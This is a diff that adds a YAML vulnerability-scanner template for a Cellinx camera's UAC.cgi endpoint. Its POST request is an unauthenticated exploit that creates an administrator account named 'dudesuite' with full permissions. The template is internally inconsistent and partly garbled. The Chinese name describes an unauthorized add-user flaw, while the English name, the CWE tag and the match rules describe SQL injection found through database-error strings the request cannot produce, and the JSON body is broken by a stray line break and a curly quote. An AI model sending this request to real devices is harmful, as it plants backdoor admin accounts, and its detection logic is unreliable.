@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1439
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /cgi-bin/UAC.cgi?TYPE=json
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: |-
+      {"jsonData": {"username":"guest","password":"","option":"add_user", "data":{"username":"dudesuite","password":"dudesuite","r
+
+      permission":{"is_admin":"1","view":"1","ptz":"1","setting":“1","dout":"1"}}}}
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cellinx 摄像机 uac.cgi 存在未授权添加用户漏洞。
+    Description: |-
+      未授权访问漏洞表示系统、应用程序或资源未正确实施访问控制机制，导致未经授权的用户或实体可以访问受限资源或执行受限操作。这种漏洞使攻击者能够绕过身份验证、访问敏感数据、修改数据或执行其他未授权的操作。未授权访问漏洞可能由许多因素引起，例如配置错误、缺乏足够的访问控制机制、弱密码或会话管理漏洞等。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="local/NVT-string.js"
+  en:
+    Name: cellinx SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: cellinx
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
